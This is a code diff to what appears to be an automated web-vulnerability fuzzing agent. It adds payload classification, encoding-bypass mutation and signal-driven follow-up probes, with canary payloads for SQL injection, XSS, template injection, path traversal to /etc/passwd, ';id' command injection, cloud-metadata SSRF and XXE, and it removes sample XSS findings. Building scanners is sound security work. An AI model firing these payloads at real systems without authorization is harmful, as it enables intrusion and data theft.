@@ -34,6 +34,14 @@ from concurrent.futures import ThreadPoolExecutor
 from html.parser import HTMLParser
 from typing import Any, Callable, Dict, Iterable, List, Optional, Sequence, Tuple
 from urllib.parse import unquote, unquote_plus, urlparse
+from agent.encoding import (
+    apply_chain_spec,
+    augment_payloads_with_encoding,
+    encoding_variants_for_feedback,
+    generate_encoding_variants,
+    summarize_encoding_library,
+    url_encode,
+)
 
 # ---------------------------------------------------------------------------
 # 1. Novelty scoring + exploration budget
@@ -207,6 +215,91 @@ def _corpus_lines(seclists_dir: Optional[str] = None, limit: int = 5000) -> Tupl
     return payloads, sources
 
 
+PAYLOAD_FAMILY_PATTERNS: List[Tuple[str, re.Pattern]] = [
+    ("sqli", re.compile(r"' OR |' OR'|\bunion\b|\bselect\b|\bsleep\s*\(|\bwaitfor\b|sql syntax|'--|--\s*$", re.I)),
+    ("xss", re.compile(r"<script|<svg|onerror\s*=|onload\s*=|onfocus\s*=|alert\s*\(|confirm\s*\(|javascript:", re.I)),
+    ("ssti", re.compile(r"\{\{.*?\}\}|\$\{.*?\}|<%=?.*?%>|#\{.*?\}", re.I)),
+    ("lfi", re.compile(r"\.\./|\.\.\\|/etc/passwd|win\.ini|%2e%2e", re.I)),
+    ("cmdi", re.compile(r"\$\([^)]+\)|`[^`]+`|;\s*(?:id|whoami|cat)\b|\|\s*(?:id|whoami|cat)\b", re.I)),
+    ("crlf", re.compile(r"%0d%0a|\r\n|%250d%250a", re.I)),
+    ("ssrf", re.compile(r"169\.254\.169\.254|127\.0\.0\.1|localhost|metadata\.google|file://", re.I)),
+    ("nosql", re.compile(r'"\$ne"|"\$gt"|"\$where"|"\$regex"|\$ne\b|\$gt\b', re.I)),
+    ("prototype_pollution", re.compile(r"__proto__|constructor\[prototype\]|prototype\[", re.I)),
+    ("open_redirect", re.compile(r"^//|evil\.|redirect=|//evil", re.I)),
+    ("polyglot", re.compile(r"\{\{7\*7\}\}.*(?:<svg|<script)|<svg.*\{\{7\*7\}\}|'\"\{\{7\*7\}\}", re.I)),
+]
+
+HYBRID_NOVELTY_BONUS_PER_FAMILY = 0.15
+HYBRID_NOVELTY_BONUS_CAP = 0.45
+POLYGLOT_CANARY = "'\"{{7*7}}${7*7}}<svg/onload=confirm(1)>../../etc/passwd;id"
+
+
+def payload_families(payload: str) -> List[str]:
+    """Return the distinct vulnerability families a single payload spans."""
+    text = str(payload or "")
+    fams: List[str] = []
+    for name, rx in PAYLOAD_FAMILY_PATTERNS:
+        if rx.search(text) and name not in fams:
+            fams.append(name)
+    return fams
+
+
+def hybrid_novelty_bonus(payload: str) -> Tuple[float, List[str]]:
+    """Novelty bonus ``+0.15 * (distinct families - 1)``, capped."""
+    fams = payload_families(payload)
+    distinct = [f for f in fams if f != "polyglot"] or fams
+    if len(distinct) <= 1:
+        return 0.0, distinct
+    bonus = min(HYBRID_NOVELTY_BONUS_CAP, HYBRID_NOVELTY_BONUS_PER_FAMILY * (len(distinct) - 1))
+    return round(bonus, 3), distinct
+
+
+def polyglot_first_probe(
+    payloads: Sequence[Dict[str, Any]],
+    *,
+    fresh: bool = False,
+    url_position: bool = False,
+    count: Optional[int] = None,
+) -> List[Dict[str, Any]]:
+    """Prepend a small multi-family polyglot canary at a fresh injection point."""
+    items = [dict(p) for p in (payloads or [])]
+    if not fresh:
+        return items[:count] if count is not None else items
+    canary = POLYGLOT_CANARY.replace(" ", "%20") if url_position else POLYGLOT_CANARY
+    if any(str(p.get("payload") or "") == canary for p in items):
+        return items[:count] if count is not None else items
+    probe = {
+        "payload": canary,
+        "category": "polyglot",
+        "technique": "polyglot-first multi-family canary",
+        "rationale": "fresh injection point: first probe spans xss/ssti/lfi/cmdi",
+        "families": ["xss", "ssti", "lfi", "cmdi"],
+    }
+    items.insert(0, probe)
+    # Derive encoded polyglot variants from this fresh canary so encoding
+    # bypasses participate in the normal per-round exploration budget.
+    try:
+        existing = {str(p.get("payload") or "") for p in items}
+        encoded = generate_encoding_variants(
+            [{"payload": canary, "category": "polyglot"}],
+            count=2,
+            url_position=url_position,
+            avoid=existing,
+        )
+        for variant in encoded:
+            if count is not None and count > 0 and len(items) >= count:
+                break
+            variant = dict(variant)
+            variant["parent_payload"] = canary
+            variant["technique"] = "polyglot-first encoded probe: " + str(variant.get("technique") or "")
+            items.append(variant)
+    except Exception:
+        pass
+    if count is not None and count > 0:
+        items = items[:count]
+    return items
+
+
 class NoveltyScorer:
     """Deterministic approximate embedding-distance novelty scorer."""
 
@@ -252,12 +345,17 @@ class NoveltyScorer:
         in_known = bool(low and (low in self.known or dec_low in self.known_decoded))
         if in_known:
             score = min(score, 0.25)
+        bonus, families = hybrid_novelty_bonus(text)
+        score = min(1.0, score + bonus)
         score = round(max(0.0, min(1.0, score)), 3)
         return {
             "score": score,
             "cosine": round(cosine, 3),
             "in_known_corpus": in_known,
             "structural_terms": terms,
+            "families": families,
+            "hybrid_bonus": bonus,
+            "hybrid": len(families) > 1,
             "high_novelty": score >= NOVELTY_HIGH_THRESHOLD,
         }
 
@@ -287,6 +385,8 @@ def annotate_payloads(
                 "score": rec["score"],
                 "in_known_corpus": rec["in_known_corpus"],
                 "structural_terms": rec["structural_terms"][:8],
+                "families": rec.get("families") or [],
+                "hybrid_bonus": rec.get("hybrid_bonus", 0.0),
                 "high_novelty": rec["high_novelty"],
             }
         out.append(item)
@@ -314,21 +414,28 @@ def synthetic_novel_payloads(
     out: List[Dict[str, Any]] = []
     seen: set = set()
 
-    def add(payload: str, category: str, technique: str, parent: str = "") -> None:
+    def add(
+        payload: str,
+        category: str,
+        technique: str,
+        parent: str = "",
+        extra: Optional[Dict[str, Any]] = None,
+    ) -> None:
         p = _url_safe_payload(payload, url_position)
         if not p or p in seen:
             return
         seen.add(p)
-        out.append(
-            {
-                "payload": p,
-                "category": category,
-                "technique": technique,
-                "rationale": "high-novelty exploration variant",
-                "parent_payload": parent,
-                "mutation": "exploration_budget",
-            }
-        )
+        record: Dict[str, Any] = {
+            "payload": p,
+            "category": category,
+            "technique": technique,
+            "rationale": "high-novelty exploration variant",
+            "parent_payload": parent,
+            "mutation": "exploration_budget",
+        }
+        if extra:
+            record.update(extra)
+        out.append(record)
 
     base = [
         ("%2527%2520OR%2520%25271%2527%253D%25271", "sqli", "double-encoded quoted tautology"),
@@ -347,21 +454,56 @@ def synthetic_novel_payloads(
         ("__proto__.isAdmin%3Dtrue", "prototype_pollution", "prototype dotted setter probe"),
         ("%2F%2Fevil.example%2F%252F%252Ftarget", "open_redirect", "protocol-relative double slash"),
     ]
-    for payload, category, technique in base:
+    seeds_list = [s for s in (seeds or []) if isinstance(s, dict) and s.get("payload")]
+    # Keep a short hardcoded seed prefix, then derive encoding variants from
+    # the caller's actual payloads before topping up with remaining classics.
+    for payload, category, technique in base[: max(1, count // 2)]:
         add(payload, category, technique)
         if len(out) >= count:
             return out[:count]
-    for seed in seeds or []:
+    for seed in seeds_list:
         if len(out) >= count:
             break
         raw = str(seed.get("payload") or "")
         if not raw:
             continue
-        cat = str(seed.get("category") or "novel")
+        cat = str(seed.get("category") or "generic")
+        try:
+            variants = generate_encoding_variants(
+                [seed],
+                count=max(1, count - len(out)),
+                url_position=url_position,
+                avoid=seen,
+                max_per_seed=2,
+            )
+        except Exception:
+            variants = []
+        for variant in variants:
+            if len(out) >= count:
+                break
+            extra = {
+                "parent_payload": variant.get("parent_payload") or raw,
+                "mutation": "encoding_variant",
+                "encoding": variant.get("encoding"),
+                "rationale": variant.get("rationale") or "high-novelty exploration variant",
+            }
+            add(
+                str(variant.get("payload") or ""),
+                str(variant.get("category") or cat),
+                str(variant.get("technique") or "encoding variant"),
+                raw,
+                extra=extra,
+            )
+        if len(out) >= count:
+            break
         if "%" in raw:
             add(raw.replace("%", "%25"), cat, "double-percent re-encoding variant", raw)
         else:
             add(raw + "%20%2F%2Aprobe%2A%2F", cat, "inline comment suffix variant", raw)
+    for payload, category, technique in base[max(1, count // 2):]:
+        if len(out) >= count:
+            break
+        add(payload, category, technique)
     return out[:count]
 
 
@@ -533,12 +675,227 @@ def _hit_explained(hit: Dict[str, Any], findings: Sequence[Dict[str, Any]]) -> b
     return False
 
 
+# ---------------------------------------------------------------------------
+# 2b. Curiosity engine: deterministic signal-adjacency follow-ups
+# ---------------------------------------------------------------------------
+SIGNAL_ADJACENCY: Dict[str, List[str]] = {
+    "reflection": ["xss", "ssti", "crlf", "redirect"],
+    "xss": ["ssti", "crlf", "redirect"],
+    "sqli": ["nosql", "orm"],
+    "sql_error": ["nosql", "orm"],
+    "timing": ["ssrf", "cmdi", "race"],
+    "ssti": ["xss", "crlf"],
+    "lfi": ["ssrf", "xss", "cmdi"],
+    "cmdi": ["ssrf", "lfi"],
+    "ssrf": ["open_redirect", "lfi", "xxe"],
+    "crlf": ["xss", "redirect"],
+    "nosql": ["sqli", "orm"],
+    "redirect": ["xss", "crlf"],
+    "open_redirect": ["xss", "crlf"],
+    "race": ["authz", "ssrf"],
+    "authz": ["idor", "race"],
+    "info": ["authz", "xss", "sqli"],
+}
+
+FAMILY_CANARIES: Dict[str, List[Tuple[str, str, str]]] = {
+    "nosql": [('{"$ne":null}', "nosqli", "nosql operator probe"), ('{"$gt":""}', "nosqli", "nosql gt probe")],
+    "orm": [("' OR 1=1--", "sqli", "ORM query breakout"), ('" OR "1"="1', "sqli", "ORM quoted breakout")],
+    "xss": [("<svg/onload=confirm(1)>", "xss", "svg handler canary"), ("'><img src=x onerror=confirm(1)>", "xss", "attribute breakout")],
+    "ssti": [("{{7*7}}", "ssti", "template math canary"), ("${7*7}", "ssti", "nested template canary")],
+    "crlf": [("%0d%0aX-Zipia-Canary: 1", "crlf", "crlf header canary")],
+    "open_redirect": [("//evil.example/", "open_redirect", "protocol-relative redirect"), ("https://evil.example/", "open_redirect", "absolute redirect")],
+    "redirect": [("//evil.example/", "open_redirect", "protocol-relative redirect"), ("https://evil.example/", "open_redirect", "absolute redirect")],
+    "lfi": [("../../../../etc/passwd", "lfi", "path traversal canary"), ("....//....//etc/passwd", "lfi", "mixed traversal canary")],
+    "cmdi": [(";id", "cmdi", "command separator canary"), ("$(id)", "cmdi", "command substitution canary")],
+    "ssrf": [("http://169.254.169.254/latest/meta-data/", "ssrf", "metadata target"), ("http://127.0.0.1:80/", "ssrf", "loopback target")],
+    "race": [("1", "race", "concurrent state canary")],
+    "authz": [("1", "authz", "cross-identity resource check")],
+    "idor": [("1", "authz", "object id differential"), ("2", "authz", "object id differential")],
+    "xxe": [('<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><x>&xxe;</x>', "xxe", "xxe entity canary")],
+    "sqli": [("' OR '1'='1' --", "sqli", "quoted tautology"), ("'\"", "sqli", "quote error probe")],
+}
+
+
+def signal_trigger_families(
+    signals: Optional[Iterable[Any]] = None,
+    reasons: Optional[Iterable[Any]] = None,
+) -> List[str]:
+    """Map raw anomaly signals/reasons to adjacency-table trigger families."""
+    triggers: List[str] = []
+
+    def add(name: str) -> None:
+        if name and name not in triggers:
+            triggers.append(name)
+
+    tokens = [str(s or "").lower() for s in (signals or [])] + [str(r or "").lower() for r in (reasons or [])]
+    for sig in tokens:
+        if not sig:
+            continue
+        if "reflect" in sig or "unescaped_xss" in sig or sig == "xss":
+            add("reflection")
+        if "sql_error" in sig or "sqli" in sig or "sql syntax" in sig:
+            add("sql_error")
+        if "timing" in sig or "sleep(" in sig or "time_based" in sig:
+            add("timing")
+        if "template_math_eval" in sig or "ssti" in sig:
+            add("ssti")
+        if "lfi" in sig or "traversal" in sig:
+            add("lfi")
+        if "command_injection" in sig or "uid" in sig or "cmdi" in sig:
+            add("cmdi")
+        if "redirect" in sig:
+            add("open_redirect")
+        if "crlf" in sig or "header_injection" in sig:
+            add("crlf")
+        if "ssrf" in sig:
+            add("ssrf")
+        if "nosql" in sig:
+            add("nosql")
+        if "race" in sig or "toctou" in sig:
+            add("race")
+        if "authz" in sig or "idor" in sig or "bola" in sig:
+            add("authz")
+        if sig in ("info", "information_disclosure", "info_disclosure"):
+            add("info")
+    # Signal families already in canonical form (e.g. caller passes ["reflection"]).
+    for raw in tokens:
+        if raw in SIGNAL_ADJACENCY:
+            add(raw)
+    return triggers
+
+
+def signal_adjacency(signals: Optional[Iterable[Any]] = None, reasons: Optional[Iterable[Any]] = None) -> List[str]:
+    """Return deterministic adjacent families for observed signals/reasons."""
+    out: List[str] = []
+    for trigger in signal_trigger_families(signals, reasons):
+        for fam in SIGNAL_ADJACENCY.get(trigger, []):
+            if fam != trigger and fam not in out:
+                out.append(fam)
+    return out
+
+
+def _tried_set(tried_families: Optional[Iterable[Any]]) -> set:
+    tried: set = set()
+    for item in tried_families or []:
+        if isinstance(item, dict):
+            for key in ("dedupe_key", "adjacent_family", "family", "signal_family"):
+                if item.get(key):
+                    tried.add(str(item.get(key)).lower())
+            continue
+        text = str(item or "").strip().lower()
+        if not text:
+            continue
+        tried.add(text)
+        if ":" in text:
+            tried.add(text.rsplit(":", 1)[-1])
+    return tried
+
+
+def plan_cross_category_follow_up(
+    signals: Optional[Iterable[Any]] = None,
+    reasons: Optional[Iterable[Any]] = None,
+    *,
+    tried_families: Optional[Iterable[Any]] = None,
+    existing_keys: Optional[Iterable[Any]] = None,
+    limit: int = 6,
+) -> List[Dict[str, Any]]:
+    """Emit deterministic ``cross_category_follow_up`` intent specs.
+
+    Capped by exhaustion of each trigger's adjacent-family list: once every
+    adjacent family has been tried/queued, no further follow-ups are emitted.
+    """
+    triggers = signal_trigger_families(signals, reasons)
+    tried = _tried_set(tried_families) | _tried_set(existing_keys)
+    out: List[Dict[str, Any]] = []
+    max_items = max(0, int(limit or 0))
+    for trigger in triggers:
+        for family in SIGNAL_ADJACENCY.get(trigger, []):
+            if len(out) >= max_items:
+                return out
+            if family == trigger:
+                continue
+            key = f"cross-category:{trigger}:{family}".lower()
+            if key in tried or family.lower() in tried:
+                continue
+            canaries = FAMILY_CANARIES.get(family, [])
+            out.append(
+                {
+                    "type": "cross_category_follow_up",
+                    "action": "cross_category_follow_up",
+                    "cross_category_follow_up": True,
+                    "signal_family": trigger,
+                    "adjacent_family": family,
+                    "family": family,
+                    "category": family,
+                    "rationale": f"{trigger} signal is adjacent to {family}; test the adjacent family",
+                    "dedupe_key": key,
+                    "payloads": list(canaries[:3]),
+                }
+            )
+    return out
+
+
+def curiosity_exhausted(
+    signals: Optional[Iterable[Any]] = None,
+    reasons: Optional[Iterable[Any]] = None,
+    *,
+    tried_families: Optional[Iterable[Any]] = None,
+    existing_keys: Optional[Iterable[Any]] = None,
+) -> bool:
+    """True when observed signals exist and every adjacent family has been tried."""
+    triggers = signal_trigger_families(signals, reasons)
+    if not triggers:
+        return False
+    return not plan_cross_category_follow_up(
+        signals,
+        reasons,
+        tried_families=tried_families,
+        existing_keys=existing_keys,
+        limit=1,
+    )
+
+
+class CuriosityTracker:
+    """Small deterministic tracker for signal-adjacency curiosity bounds."""
+
+    def __init__(self, tried_families: Optional[Iterable[Any]] = None) -> None:
+        self.tried: List[str] = []
+        for item in tried_families or []:
+            self.record_tried(item)
+
+    def record_tried(self, item: Any) -> None:
+        text = str(item or "").strip().lower()
+        if text and text not in self.tried:
+            self.tried.append(text)
+
+    def next_followups(
+        self,
+        signals: Optional[Iterable[Any]] = None,
+        reasons: Optional[Iterable[Any]] = None,
+        *,
+        limit: int = 6,
+    ) -> List[Dict[str, Any]]:
+        return plan_cross_category_follow_up(
+            signals,
+            reasons,
+            tried_families=self.tried,
+            limit=limit,
+        )
+
+    def exhausted(self, signals: Optional[Iterable[Any]] = None, reasons: Optional[Iterable[Any]] = None) -> bool:
+        return curiosity_exhausted(signals, reasons, tried_families=self.tried)
+
+    def to_dict(self) -> Dict[str, Any]:
+        return {"tried_families": list(self.tried)}
+
+
 def assess_anomalies(
     enriched: Iterable[Dict[str, Any]],
     baseline: Dict[str, Any],
     findings: Optional[Sequence[Dict[str, Any]]] = None,
     leads_count: int = 0,
     observations_count: int = 0,
+    tried_families: Optional[Iterable[Any]] = None,
 ) -> Dict[str, Any]:
     items = list(enriched or [])
     findings = list(findings or [])
@@ -551,12 +908,16 @@ def assess_anomalies(
     timing_count = 0
     anomalies = 0
     focused_unexplained = 0
+    all_signals: List[str] = []
     base_len = abs(float(baseline.get("length") or 0.0))
     for h in items:
         if h.get("baseline_like") and not h.get("signals"):
             continue
         anomalies += 1
         sigs = list(h.get("signals") or [])
+        for _s in sigs:
+            if _s not in all_signals:
+                all_signals.append(_s)
         local = 0.0
         focused = False
         if sigs:
@@ -621,6 +982,13 @@ def assess_anomalies(
     if observations_count:
         score += min(1.0, 0.25 * observations_count)
     level = "none" if anomalies == 0 else ("high" if score >= 10 else ("medium" if score >= 4 else "low"))
+    triggers = signal_trigger_families(all_signals, reasons)
+    follow_ups = plan_cross_category_follow_up(
+        all_signals,
+        reasons,
+        tried_families=tried_families,
+        limit=6,
+    )
     return {
         "anomalies": anomalies,
         "score": round(score, 2),
@@ -636,6 +1004,9 @@ def assess_anomalies(
         # Deep escalation is for focused ambiguous leads (filter/reflection/
         # timing/partial error), not diffuse high-volume soft diffs.
         "promising": bool(anomalies > 0 and focused_unexplained > 0 and score >= 2.0),
+        "signal_families": triggers,
+        "cross_category_follow_up": follow_ups,
+        "curiosity_exhausted": bool(triggers) and not follow_ups,
     }
 
 
@@ -844,9 +1215,11 @@ def generate_feedback_mutations(
         return []
     seen = set(str(x) for x in (avoid or []))
     out: List[Dict[str, Any]] = []
+    enc_reserve = min(2, max(1, count // 4)) if feedback else 0
+    hard_limit = max(0, count - enc_reserve)
 
     def add(payload: str, category: str, technique: str, reason: str, parent: str = "") -> None:
-        if len(out) >= count:
+        if len(out) >= hard_limit:
             return
         p = _url_safe_payload(payload, url_position)
         if not p or p in seen:
@@ -908,6 +1281,29 @@ def generate_feedback_mutations(
             add(parent + "%20%2F%2Aprobe%2A%2F", cat, "feedback mutation: inline comment suffix", "differential response without signal", parent)
             if "%" in parent:
                 add(parent.replace("%", "%25"), cat, "feedback mutation: double-percent re-encoding", "differential response without signal", parent)
+    if feedback and len(out) < count:
+        try:
+            enc_muts = encoding_variants_for_feedback(
+                feedback,
+                count=count - len(out),
+                avoid=seen,
+                url_position=url_position,
+            )
+        except Exception:
+            enc_muts = []
+        for variant in enc_muts:
+            if len(out) >= count:
+                break
+            p = _url_safe_payload(str(variant.get("payload") or ""), url_position)
+            if not p or p in seen:
+                continue
+            seen.add(p)
+            rec = dict(variant)
+            rec["payload"] = p
+            rec.setdefault("mutation", "feedback_guided")
+            rec.setdefault("mutation_reason", "feedback-guided encoding variant")
+            rec.setdefault("rationale", f"feedback-guided encoding mutation from {str(rec.get('parent_payload') or '')[:100]}")
+            out.append(rec)
     return out[:count]
 
 
@@ -1844,53 +2240,6 @@ def build_graph_html(
     fuzzed_with: '#8a8a8a', reveals_resource: '#737373', confirmed_finding: '#262626',
     observed_feedback: '#7a7a7a', probe: '#999999'
   };
-  const EXAMPLE_FINDINGS = [
-    {
-      id: 'example-1',
-      title: 'Reflected XSS in search query parameter',
-      severity: 'high',
-      category: 'Cross-Site Scripting (Reflected)',
-      confidence: 0.92,
-      verified: true,
-      cwe: 'CWE-79',
-      cvss: '6.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N)',
-      method: 'GET',
-      url: 'http://127.0.0.1:3000/search?q=',
-      parameter: 'q',
-      payload: '<script>alert(document.domain)<\/script>',
-      description: 'The q parameter is echoed into the HTML response without output encoding. A crafted link causes attacker-controlled script to run in the victim\'s browser in the context of the application origin.',
-      impact: 'An attacker can run JavaScript in a victim\'s session, read page content, perform actions as the user, or redirect them to a malicious site after the victim opens a crafted link.',
-      steps_to_reproduce: [
-        'Open http://127.0.0.1:3000/search in a browser.',
-        'Replace the q parameter with the payload shown below, URL-encoded.',
-        'Load the resulting URL.',
-        'Observe that the script executes and the alert dialog shows the page origin.'
-      ],
-      poc: 'curl -s -G "http://127.0.0.1:3000/search" \\\n  --data-urlencode "q=<script>alert(document.domain)<\/script>" | grep -n "alert(document.domain)"',
-      request: 'GET /search?q=%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E HTTP/1.1\nHost: 127.0.0.1:3000\nAccept: text/html\nUser-Agent: Zipia/2.5.0',
-      response: 'HTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8\n\n<h1>Results for <script>alert(document.domain)<\/script></h1>',
-      evidence: 'Payload returned unencoded inside the response body at offset 214. Script execution confirmed in a headless browser (dialog text: 127.0.0.1).',
-      remediation: 'Apply contextual output encoding to all reflected input, prefer a templating engine with auto-escaping, and add a restrictive Content-Security-Policy that disallows inline scripts.',
-      references: ['https://owasp.org/www-community/attacks/xss/', 'https://cwe.mitre.org/data/definitions/79.html']
-    },
-    {
-      id: 'example-2',
-      title: 'Missing security headers on application responses',
-      severity: 'low',
-      category: 'Security Misconfiguration',
-      confidence: 0.99,
-      verified: true,
-      cwe: 'CWE-693',
-      method: 'GET',
-      url: 'http://127.0.0.1:3000/',
-      description: 'Responses do not include Content-Security-Policy, X-Content-Type-Options or Strict-Transport-Security headers, which reduces defense in depth against injection and downgrade attacks.',
-      impact: 'Browser-side protections that limit the damage of other flaws are not enabled.',
-      steps_to_reproduce: ['Request the application root.', 'Inspect the response headers and note the absence of the headers listed above.'],
-      poc: 'curl -sI http://127.0.0.1:3000/',
-      response: 'HTTP/1.1 200 OK\nContent-Type: text/html; charset=UTF-8\nAccess-Control-Allow-Origin: *',
-      remediation: 'Set Content-Security-Policy, X-Content-Type-Options: nosniff, and Strict-Transport-Security (when served over HTTPS) at the web server or middleware layer.'
-    }
-  ];
   const NODE_W = 260, NODE_H = 104, GAP_X = 116, GAP_Y = 30;
   const state = {
     data: initial, hidden: new Set(), search: '', selected: null,
@@ -2438,12 +2787,14 @@ def build_graph_html(
     try { const next = await apiJson('/api/graph'); if (applyGraph(next) && APP.activeView === 'coverage') loadCoverage(); } catch (e) {}
   }
   function renderFindings(){
-    const real = APP.findings || [];
-    const isExample = !real.length;
-    const all = isExample ? EXAMPLE_FINDINGS : real;
+    const all = APP.findings || [];
     const sub = $('findings-sub');
-    if (sub) sub.textContent = isExample ? 'No live findings yet. Showing 2 example findings so you can see the report format.' : `${all.length} finding(s) from the live backend API`;
+    if (sub) sub.textContent = all.length ? `${all.length} finding(s) from the live backend API` : 'No live findings yet.';
     const host = $('findings-list');
+    if (!all.length) {
+      host.innerHTML = '<div class="side-card">No live findings yet.</div>';
+      return;
+    }
     const rank = {critical:0, high:1, medium:2, low:3, info:4};
     const sevOf = f => String(f.severity || 'info').toLowerCase();
     const first = (f, keys) => { for (const k of keys) { if (f[k] != null && f[k] !== '' && !(Array.isArray(f[k]) && !f[k].length)) return f[k]; } return null; };
@@ -2497,10 +2848,9 @@ def build_graph_html(
       const open = APP.openF && APP.openF.has(i) ? ' open' : '';
       return `<div class="fcard${open}" data-i="${i}"><div class="fhead"><span class="sev ${esc(sev)}">${esc(sev.toUpperCase())}</span><span class="ttl">${esc(title)}</span><span class="meta">${esc(cat || '')}${conf != null ? ' | conf ' + esc(conf) : ''}</span><span class="chev">&#9656;</span></div><div class="fbody">${body}</div></div>`;
     }).join('');
-    const banner = isExample ? '<div class="side-card" style="margin-bottom:12px"><strong>Example data.</strong> These are sample findings, not results from your target. Real findings replace them automatically.</div>' : '';
-    host.innerHTML = `${banner}<div class="fbar">${chips}<button class="fbtn right" data-dl="all">Download all (.md)</button></div>${cards || '<div class="side-card">No findings match this filter.</div>'}`;
+    host.innerHTML = `<div class="fbar">${chips}<button class="fbtn right" data-dl="all">Download all (.md)</button></div>${cards || '<div class="side-card">No findings match this filter.</div>'}`;
   }
-  function curList(){ return (APP.findings && APP.findings.length) ? APP.findings : EXAMPLE_FINDINGS; }
+  function curList(){ return APP.findings || []; }
   function findingMarkdown(f){
     const str = v => v == null ? '' : (typeof v === 'string' ? v : JSON.stringify(v, null, 2));
     const first = keys => { for (const k of keys) if (f[k] != null && f[k] !== '' && !(Array.isArray(f[k]) && !f[k].length)) return f[k]; return null; };
@@ -2533,7 +2883,7 @@ def build_graph_html(
     const copy = t.closest && t.closest('[data-copy]');
     if (copy) { const txt = APP.copyStore[+copy.getAttribute('data-copy')] || ''; (navigator.clipboard ? navigator.clipboard.writeText(txt) : Promise.reject()).catch(() => { const ta = document.createElement('textarea'); ta.value = txt; document.body.appendChild(ta); ta.select(); try { document.execCommand('copy'); } catch (e) {} ta.remove(); }); copy.textContent = 'Copied'; setTimeout(() => { copy.textContent = 'Copy'; }, 1200); return; }
     const dl = t.closest && t.closest('[data-dl]');
-    if (dl) { const v = dl.getAttribute('data-dl'); if (v === 'all') downloadText('zipia-findings-report.md', '# Zipia findings report\n\n' + curList().map(findingMarkdown).join('\n\n---\n\n') + '\n'); else downloadText('finding-' + v + '.md', findingMarkdown(curList()[+v])); return; }
+    if (dl) { const v = dl.getAttribute('data-dl'); const list = curList(); if (!list.length) return; if (v === 'all') downloadText('zipia-findings-report.md', '# Zipia findings report\n\n' + list.map(findingMarkdown).join('\n\n---\n\n') + '\n'); else { const item = list[+v]; if (item) downloadText('finding-' + v + '.md', findingMarkdown(item)); } return; }
     const chip = t.closest && t.closest('[data-sev]');
     if (chip) { APP.sevFilter = chip.getAttribute('data-sev'); renderFindings(); return; }
     const head = t.closest && t.closest('.fhead');
@@ -2787,19 +3137,49 @@ def start_graph_server(
                 severity_order = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
                 findings = []
                 for n in nodes:
-                    if str(n.get("type") or "") != "finding":
+                    if str(n.get("type") or n.get("kind") or "") != "finding":
                         continue
-                    sev = str(n.get("severity") or "info").lower()
+                    d = n.get("data") if isinstance(n.get("data"), dict) else {}
+                    def pick(*keys: str) -> Any:
+                        for k in keys:
+                            v = n.get(k)
+                            if v not in (None, "", [], {}):
+                                return v
+                            v = d.get(k)
+                            if v not in (None, "", [], {}):
+                                return v
+                        return None
+
+                    sev = str(pick("severity") or "info").lower()
+                    poc_raw = pick("poc") or {}
+                    if isinstance(poc_raw, dict):
+                        poc_text = str(poc_raw.get("curl") or "")
+                        steps = list(poc_raw.get("steps") or [])
+                        http_req = str(poc_raw.get("http_request") or "")
+                        resp_text = str(poc_raw.get("response_snippet") or "")
+                    else:
+                        poc_text = str(poc_raw or "")
+                        steps = []
+                        http_req = ""
+                        resp_text = ""
                     findings.append(
                         {
                             "id": str(n.get("id") or ""),
-                            "title": str(n.get("label") or n.get("title") or ""),
+                            "title": str(pick("title") or n.get("label") or ""),
                             "severity": sev,
-                            "category": str(n.get("category") or ""),
-                            "payload": str(n.get("payload") or ""),
-                            "evidence": str(n.get("evidence") or n.get("summary") or ""),
-                            "confidence": n.get("confidence"),
-                            "payload_short": str(n.get("payload") or "")[:120],
+                            "category": str(pick("category") or ""),
+                            "payload": str(pick("payload") or ""),
+                            "evidence": str(pick("evidence") or pick("summary") or ""),
+                            "confidence": pick("confidence"),
+                            "payload_short": str(pick("payload") or "")[:120],
+                            "verified": bool(pick("verified")),
+                            "url": str(pick("url") or pick("endpoint") or ""),
+                            "method": str(pick("method") or ""),
+                            "parameter": str(pick("param") or pick("parameter") or ""),
+                            "poc": poc_text,
+                            "steps_to_reproduce": steps,
+                            "request": http_req,
+                            "response": resp_text,
                         }
                     )
                 findings.sort(key=lambda f: (severity_order.get(f["severity"], 9), f["title"]))
